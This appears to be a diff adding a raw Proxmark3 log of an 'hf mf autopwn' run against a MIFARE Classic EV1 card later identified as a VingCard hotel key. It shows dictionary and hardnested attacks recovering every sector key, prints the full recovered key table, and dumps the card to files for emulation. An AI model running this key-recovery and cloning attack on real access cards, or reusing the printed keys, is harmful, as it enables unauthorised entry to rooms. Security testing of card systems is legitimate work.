@@ -1,0 +1,195 @@
+[+] loaded `/Users/cindersocket/.proxmark3/preferences.json`
+[+] execute command from commandline: hf mf autopwn --1k -s 0 -a -k A0A1A2A3A4A5 --suffix capture19
+
+[+] Using UART port /dev/cu.usbmodem1101
+[+] Communicating with PM3 over USB-CDC
+[+] Max frame size: 624 bytes
+[+] Emulator memory: 8192 bytes
+[usb|script] pm3 --> hf mf autopwn --1k -s 0 -a -k A0A1A2A3A4A5 --suffix capture19
+
+[=] MIFARE Classic EV1 card detected
+[+] loaded 13 user keys
+[+] loaded 64 hardcoded keys
+[=] Running strategy 1
+[=] .
+[=] Running strategy 2
+[=] ..
+[+] Target sector   0 key type A -- found valid key [ A0A1A2A3A4A5 ]
+[+] Target sector   0 key type B -- found valid key [ B578F38A5C61 ]
+[+] Target sector   2 key type A -- found valid key [ A0A1A2A3A4A5 ]
+[+] Target sector   2 key type B -- found valid key [ 0000014B5C31 ]
+[+] Target sector   3 key type A -- found valid key [ FFFFFFFFFFFF ]
+[+] Target sector   3 key type B -- found valid key [ FFFFFFFFFFFF ]
+[+] Target sector   4 key type A -- found valid key [ FFFFFFFFFFFF ]
+[+] Target sector   4 key type B -- found valid key [ FFFFFFFFFFFF ]
+[+] Target sector   5 key type A -- found valid key [ FFFFFFFFFFFF ]
+[+] Target sector   5 key type B -- found valid key [ FFFFFFFFFFFF ]
+[+] Target sector   6 key type A -- found valid key [ FFFFFFFFFFFF ]
+[+] Target sector   7 key type A -- found valid key [ FFFFFFFFFFFF ]
+[+] Target sector   7 key type B -- found valid key [ FFFFFFFFFFFF ]
+[+] Target sector   8 key type A -- found valid key [ FFFFFFFFFFFF ]
+[+] Target sector   8 key type B -- found valid key [ FFFFFFFFFFFF ]
+[+] Target sector   9 key type A -- found valid key [ FFFFFFFFFFFF ]
+[+] Target sector   9 key type B -- found valid key [ FFFFFFFFFFFF ]
+[+] Target sector  10 key type A -- found valid key [ FFFFFFFFFFFF ]
+[+] Target sector  10 key type B -- found valid key [ FFFFFFFFFFFF ]
+[+] Target sector  11 key type A -- found valid key [ FFFFFFFFFFFF ]
+[+] Target sector  11 key type B -- found valid key [ FFFFFFFFFFFF ]
+[+] Target sector  12 key type A -- found valid key [ FFFFFFFFFFFF ]
+[+] Target sector  12 key type B -- found valid key [ FFFFFFFFFFFF ]
+[+] Target sector  13 key type A -- found valid key [ FFFFFFFFFFFF ]
+[+] Target sector  13 key type B -- found valid key [ FFFFFFFFFFFF ]
+[+] Target sector  14 key type A -- found valid key [ FFFFFFFFFFFF ]
+[+] Target sector  14 key type B -- found valid key [ FFFFFFFFFFFF ]
+[+] Target sector  15 key type A -- found valid key [ FFFFFFFFFFFF ]
+[+] Target sector  15 key type B -- found valid key [ FFFFFFFFFFFF ]
+[+] Target sector  16 key type A -- found valid key [ 5C8FF9990DA2 ]
+[+] Target sector  16 key type B -- found valid key [ D01AFEEB890A ]
+[+] Target sector  17 key type A -- found valid key [ 75CCB59C9BED ]
+[+] Target sector  17 key type B -- found valid key [ 4B791BEA7BCC ]
+
+[=] ---------+---------+---------------------------------------------------------+---------------------------+---------------
+[=]          |         |                                                         | Expected to bruteforce    |
+[=]  Time    | #nonces | Activity                                                | #states                   | Estimated
+[=] ---------+---------+---------------------------------------------------------+---------------------------+---------------
+[=]        0 |       0 | Start using 16 threads and NEON SIMD core               |                           |               
+[=]        0 |       0 | Brute force benchmark: 1740 million (2^30.7) keys/s     |           140737488355328 |           22h 
+[=]        0 |       0 | Loaded 0 RAW / 351 LZ4 / 0 BZ2 in  347 ms               |           140737488355328 |           22h 
+[=]        0 |       0 | Using 239 precalculated bitflip state tables            |           140737488355328 |           22h 
+[=]        2 |     136 | Apply bit flip properties                               |              244857602048 |          2min 
+[=]        3 |     272 | Apply bit flip properties                               |               96061489152 |           55s 
+[=]        4 |     407 | Apply bit flip properties                               |               89663913984 |           52s 
+[=]        5 |     543 | Apply bit flip properties                               |               89314918400 |           51s 
+[=]        6 |     677 | Apply bit flip properties                               |               89314918400 |           51s 
+[=]        7 |     813 | Apply bit flip properties                               |               89314918400 |           51s 
+[=]        8 |     947 | Apply bit flip properties                               |               89314918400 |           51s 
+[=]        9 |    1080 | Apply bit flip properties                               |               89314918400 |           51s 
+[=]       10 |    1215 | Apply bit flip properties                               |               89314918400 |           51s 
+[=]       11 |    1351 | Apply bit flip properties                               |               89314918400 |           51s 
+[=]       12 |    1485 | Apply bit flip properties                               |               89314918400 |           51s 
+[=]       13 |    1620 | Apply bit flip properties                               |               89314918400 |           51s 
+[=]       14 |    1749 | Apply Sum property. Sum(a0) = 128                       |                8963529728 |            5s 
+[=]       15 |    1880 | Apply bit flip properties                               |                4298845696 |            2s 
+[=]       16 |    2010 | Apply bit flip properties                               |                4298845696 |            2s 
+[=]       17 |    2144 | Apply bit flip properties                               |                1504083712 |            1s 
+[=]       18 |    2277 | Apply bit flip properties                               |                1504083712 |            1s 
+[=]       19 |    2277 | (1. guess: Sum(a8) = 256)                               |                1504083712 |            1s 
+[=]       19 |    2277 | Apply Sum(a8) and all bytes bitflip properties          |                1017562880 |            1s 
+[=]       19 |    2277 | Brute force completed. Key found:          3001E7062D0D |                         0 |            0s 
+[=] ---------+---------+---------------------------------------------------------+---------------------------+---------------
+[+] Target sector   1 key type A -- found valid key [ 3001E7062D0D ]
+
+[=] ---------+---------+---------------------------------------------------------+---------------------------+---------------
+[=]          |         |                                                         | Expected to bruteforce    |
+[=]  Time    | #nonces | Activity                                                | #states                   | Estimated
+[=] ---------+---------+---------------------------------------------------------+---------------------------+---------------
+[=]        0 |       0 | Start using 16 threads and NEON SIMD core               |                           |               
+[=]        0 |       0 | Brute force benchmark: 1381 million (2^30.4) keys/s     |           140737488355328 |           28h 
+[=]        0 |       0 | Loaded 0 RAW / 351 LZ4 / 0 BZ2 in  250 ms               |           140737488355328 |           28h 
+[=]        0 |       0 | Using 239 precalculated bitflip state tables            |           140737488355328 |           28h 
+[=]        2 |     136 | Apply bit flip properties                               |              956140224512 |         12min 
+[=]        3 |     272 | Apply bit flip properties                               |              553824485376 |          7min 
+[=]        4 |     408 | Apply bit flip properties                               |              536009998336 |          6min 
+[=]        5 |     544 | Apply bit flip properties                               |              536009998336 |          6min 
+[=]        6 |     679 | Apply bit flip properties                               |              536009998336 |          6min 
+[=]        7 |     813 | Apply bit flip properties                               |              536009998336 |          6min 
+[=]        8 |     948 | Apply bit flip properties                               |              536009998336 |          6min 
+[=]        9 |    1082 | Apply bit flip properties                               |              536009998336 |          6min 
+[=]       10 |    1217 | Apply bit flip properties                               |              536009998336 |          6min 
+[=]       11 |    1351 | Apply bit flip properties                               |              536009998336 |          6min 
+[=]       12 |    1486 | Apply bit flip properties                               |              536009998336 |          6min 
+[=]       13 |    1616 | Apply bit flip properties                               |              536009998336 |          6min 
+[=]       14 |    1751 | Apply Sum property. Sum(a0) = 192                       |               24973148160 |           18s 
+[=]       15 |    1885 | Apply bit flip properties                               |               21296515072 |           15s 
+[=]       16 |    2015 | Apply bit flip properties                               |               34607992832 |           25s 
+[=]       17 |    2143 | Apply bit flip properties                               |               24973148160 |           18s 
+[=]       18 |    2274 | Apply bit flip properties                               |               24973148160 |           18s 
+[=]       19 |    2409 | Apply bit flip properties                               |               31148505088 |           23s 
+[=]       20 |    2409 | (1. guess: Sum(a8) = 192)                               |               31148505088 |           23s 
+[=]       20 |    2409 | Apply Sum(a8) and all bytes bitflip properties          |               28990541824 |           21s 
+[=]       20 |    2409 | (2. guess: Sum(a8) = 160)                               |               49753784320 |           36s 
+[=]       21 |    2409 | Apply Sum(a8) and all bytes bitflip properties          |               45742583808 |           33s 
+[=]       22 |    2409 | (3. guess: Sum(a8) = 128)                               |               72304132096 |           52s 
+[=]       23 |    2409 | Apply Sum(a8) and all bytes bitflip properties          |               16938150912 |           12s 
+[=]       28 |    2409 | Brute force phase:  71.04%                              |               13540177920 |           10s 
+[=]       30 |    2409 | (4. guess: Sum(a8) = 224)                               |               22373400576 |           16s 
+[=]       30 |    2409 | Apply Sum(a8) and all bytes bitflip properties          |               22349094912 |           16s 
+[=]       30 |    2409 | (5. guess: Sum(a8) = 144)                               |               38486892544 |           28s 
+[=]       30 |    2409 | Apply Sum(a8) and all bytes bitflip properties          |               18749685760 |           14s 
+[=]       32 |    2409 | (6. guess: Sum(a8) = 136)                               |               30925744128 |           22s 
+[=]       32 |    2409 | Apply Sum(a8) and all bytes bitflip properties          |                7620367872 |            6s 
+[=]       33 |    2409 | (7. guess: Sum(a8) = 176)                               |               13240004608 |           10s 
+[=]       33 |    2409 | Apply Sum(a8) and all bytes bitflip properties          |               12348249088 |            9s 
+[=]       33 |    2409 | Brute force completed. Key found:          300153103714 |                         0 |            0s 
+[=] ---------+---------+---------------------------------------------------------+---------------------------+---------------
+[+] Target sector   1 key type B -- found valid key [ 300153103714 ]
+
+[=] ---------+---------+---------------------------------------------------------+---------------------------+---------------
+[=]          |         |                                                         | Expected to bruteforce    |
+[=]  Time    | #nonces | Activity                                                | #states                   | Estimated
+[=] ---------+---------+---------------------------------------------------------+---------------------------+---------------
+[=]        0 |       0 | Start using 16 threads and NEON SIMD core               |                           |               
+[=]        0 |       0 | Brute force benchmark: 1306 million (2^30.3) keys/s     |           140737488355328 |           30h 
+[=]        0 |       0 | Loaded 0 RAW / 351 LZ4 / 0 BZ2 in  259 ms               |           140737488355328 |           30h 
+[=]        0 |       0 | Using 239 precalculated bitflip state tables            |           140737488355328 |           30h 
+[=]        1 |     135 | Apply bit flip properties                               |               81080475648 |           62s 
+[=]        3 |     271 | Apply bit flip properties                               |               11553331200 |            9s 
+[=]        4 |     406 | Apply bit flip properties                               |                6859944448 |            5s 
+[=]        5 |     542 | Apply bit flip properties                               |                6596084224 |            5s 
+[=]        6 |     675 | Apply bit flip properties                               |                6596084224 |            5s 
+[=]        7 |     810 | Apply bit flip properties                               |                6596084224 |            5s 
+[=]        8 |     944 | Apply bit flip properties                               |                6596084224 |            5s 
+[=]        9 |    1077 | Apply bit flip properties                               |                6596084224 |            5s 
+[=]       10 |    1210 | Apply bit flip properties                               |                6596084224 |            5s 
+[=]       11 |    1343 | Apply bit flip properties                               |                6596084224 |            5s 
+[=]       12 |    1475 | Apply Sum property. Sum(a0) = 136                       |                  67588352 |            0s 
+[=]       13 |    1608 | Apply bit flip properties                               |                  67588352 |            0s 
+[=]       14 |    1741 | Apply bit flip properties                               |                  39724844 |            0s 
+[=]       15 |    1872 | Apply bit flip properties                               |                  39724844 |            0s 
+[=]       16 |    1872 | (1. guess: Sum(a8) = 128)                               |                  39724844 |            0s 
+[=]       16 |    1872 | Apply Sum(a8) and all bytes bitflip properties          |                  38220000 |            0s 
+[=]       16 |    1872 | Brute force completed. Key found:          4E492A367A0E |                         0 |            0s 
+[=] ---------+---------+---------------------------------------------------------+---------------------------+---------------
+[+] Target sector   6 key type B -- found valid key [ 4E492A367A0E ]
+
+[+] -----+-----+--------------+---+--------------+----
+[+]  Sec | Blk | key A        |res| key B        |res
+[+] -----+-----+--------------+---+--------------+----
+[+]  000 | 003 | A0A1A2A3A4A5 | D | B578F38A5C61 | D 
+[+]  001 | 007 | 3001E7062D0D | H | 300153103714 | H 
+[+]  002 | 011 | A0A1A2A3A4A5 | D | 0000014B5C31 | D 
+[+]  003 | 015 | FFFFFFFFFFFF | D | FFFFFFFFFFFF | D 
+[+]  004 | 019 | FFFFFFFFFFFF | D | FFFFFFFFFFFF | D 
+[+]  005 | 023 | FFFFFFFFFFFF | D | FFFFFFFFFFFF | D 
+[+]  006 | 027 | FFFFFFFFFFFF | D | 4E492A367A0E | H 
+[+]  007 | 031 | FFFFFFFFFFFF | D | FFFFFFFFFFFF | D 
+[+]  008 | 035 | FFFFFFFFFFFF | D | FFFFFFFFFFFF | D 
+[+]  009 | 039 | FFFFFFFFFFFF | D | FFFFFFFFFFFF | D 
+[+]  010 | 043 | FFFFFFFFFFFF | D | FFFFFFFFFFFF | D 
+[+]  011 | 047 | FFFFFFFFFFFF | D | FFFFFFFFFFFF | D 
+[+]  012 | 051 | FFFFFFFFFFFF | D | FFFFFFFFFFFF | D 
+[+]  013 | 055 | FFFFFFFFFFFF | D | FFFFFFFFFFFF | D 
+[+]  014 | 059 | FFFFFFFFFFFF | D | FFFFFFFFFFFF | D 
+[+]  015 | 063 | FFFFFFFFFFFF | D | FFFFFFFFFFFF | D 
+[+]  016 | 067 | 5C8FF9990DA2 | D | D01AFEEB890A | D ( * )
+[+]  017 | 071 | 75CCB59C9BED | D | 4B791BEA7BCC | D ( * )
+[+] -----+-----+--------------+---+--------------+----
+[=] --  D:Dictionary / S:darkSide / U:User / R:Reused / N:Nested  --
+[=] --  H:Hardnested / C:statiCnested / A:keyA                    --
+[=] ( * ) These sectors used for signature. Lays outside of user memory
+[?] Hint: MAD key detected. Try `hf mf mad` for more details
+
+
+[+] Generating binary key file
+[+] Found keys have been dumped to `/Users/cindersocket/hf-mf-10272D08-key-capture19.bin`
+[=] --[ FFFFFFFFFFFF ]-- has been inserted for unknown keys where res is 0
+[=] Transferring keys to simulator memory ( ok )
+[=] Dumping card content to emulator memory (Cmd Error: 04 can occur)
+[+] Dumped 72 / 72 blocks ( ok )
+[=] downloading card content from emulator memory
+[+] Saved 1152 bytes to binary file `/Users/cindersocket/hf-mf-10272D08-dump-capture19.bin`
+[+] Saved to json file /Users/cindersocket/hf-mf-10272D08-dump-capture19.json
+[=] Autopwn execution time: 1m 18s
+
+[=] --- Hotel key ----------------------------------------------
+[+] Vendor........... VingCard
